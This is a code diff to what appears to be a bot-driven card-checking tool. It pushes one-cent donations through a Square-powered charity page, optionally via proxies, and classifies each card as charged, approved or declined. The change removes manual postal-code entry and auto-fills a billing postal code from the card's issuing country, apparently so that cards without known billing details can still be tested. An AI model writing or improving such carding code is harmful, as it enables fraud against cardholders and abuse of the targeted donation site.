@@ -1,7 +1,7 @@
 """Square (rec-safe.com) $0.01 donation gate.
 
 Bot-facing API:
-    parse_card_input(card_str) -> card_data dict or None
+    parse_card_input(card_str) -> card_data dict or None (postal auto-filled)
     run_check(card_str, proxy=None) -> result dict
     classify(result) -> 'charged' | 'approved' | 'declined' | 'error'
     should_retry(result) -> bool
@@ -236,9 +236,9 @@ def square_hydrate(session, version):
 
 
 def parse_card_input(raw: str):
-    """Parse CC|MM|YY|CVC[|POSTAL] -> Square card_data dict or None."""
+    """Parse CC|MM|YY|CVC -> Square card_data dict or None (postal auto-filled)."""
     parts = [p.strip() for p in str(raw or '').strip().split('|')]
-    if len(parts) not in (4, 5):
+    if len(parts) != 4:
         return None
     number, month, year, cvv = (
         ''.join(ch for ch in value if ch.isdigit()) for value in parts[:4]
@@ -261,9 +261,6 @@ def parse_card_input(raw: str):
         'exp_year': exp_year,
         'number': number,
     }
-    manual_postal = parts[4] if len(parts) == 5 else ''
-    if manual_postal:
-        card_data['billing_postal_code'] = manual_postal
     return card_data
 
 
@@ -275,6 +272,11 @@ def run_check(card_str: str, proxy: str | None = None) -> dict:
         raise ValueError('Invalid card format')
     session = Session(proxy=proxy)
     try:
+        # Auto-fill billing postal code from the card's issuing country.
+        country = lookup_card_country(session, card_data['number'])
+        card_data['billing_postal_code'] = (
+            COUNTRY_POSTAL_CODES.get(country) or COUNTRY_POSTAL_CODES['US']
+        )
         fg_t = capture_donate_page(session)
         version = resolve_square_version(session)
         hydrate = square_hydrate(session, version)
